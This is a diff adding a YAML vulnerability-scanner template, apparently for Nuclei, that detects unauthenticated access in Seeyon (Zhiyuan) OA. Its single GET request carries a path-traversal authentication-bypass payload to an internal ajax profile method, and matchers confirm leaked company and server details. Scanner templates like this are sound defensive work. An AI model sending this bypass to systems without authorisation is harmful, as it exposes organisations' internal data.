@@ -1,0 +1,30 @@
+id: zhiyuan-oa-unauthorized
+info:
+  name: Zhiyuan Oa Unauthorized
+  severity: low
+  tags:
+  - seeyon
+  - unauth
+  - zhiyuan
+  - misconfig
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/seeyon/personalBind.do.jpg/..;/ajax.do?method=ajaxAction&managerName=mMOneProfileManager&managerMethod=getOAProfile'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - serverIdentifier
+    - companyName
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
